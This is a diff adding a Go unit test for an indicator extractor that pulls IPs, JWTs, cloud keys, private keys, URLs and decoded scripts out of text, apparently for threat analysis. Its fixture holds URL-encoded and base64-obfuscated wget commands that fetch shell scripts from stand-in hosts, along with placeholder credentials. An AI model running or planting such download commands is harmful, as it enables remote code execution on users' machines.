@@ -52,6 +52,23 @@ func TestExtractKeysWalletsAndDecodedURLs(t *testing.T) {
 	}
 }
 
+func TestExtractNewArtifactTypes(t *testing.T) {
+	body := `export AWS_ACCESS_KEY_ID=AKIAIOSFODNN7EXAMPLE; token=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.abcdefghijk; curl http://[2001:db8::1]:8080/x; script=wget%20http%3A%2F%2Fform.example.org%2Fa.sh; echo d2dldCBodHRwOi8vYjY0LmV4YW1wbGUub3JnL3guc2g= | base64 -d; OPENAI=sk-1234567890abcdefghijklmnop; key=-----BEGIN RSA PRIVATE KEY-----\nMIIEowIBAAKCAQEAtestkeydata\n-----END RSA PRIVATE KEY-----`
+	arts := Extract(body)
+	got := map[string]bool{}
+	for _, a := range arts {
+		got[a.Type] = true
+		if a.Type == "cloud_key" && !strings.HasPrefix(a.Value, "AKIA") && !strings.HasPrefix(a.Value, "sk-") {
+			t.Errorf("bad cloud key: %q", a.Value)
+		}
+	}
+	for _, typ := range []string{"ip", "jwt", "cloud_key", "private_key", "url", "decoded_script"} {
+		if !got[typ] {
+			t.Errorf("missing %s in %+v", typ, arts)
+		}
+	}
+}
+
 func TestExtractSkipsInvalidIPAndDeduplicates(t *testing.T) {
 	arts := Extract("echo 999.1.1.1 http://a.com http://a.com")
 	if len(arts) != 2 || arts[0].Type != "url" || arts[0].Value != "http://a.com" || arts[1].Type != "domain" || arts[1].Value != "a.com" {
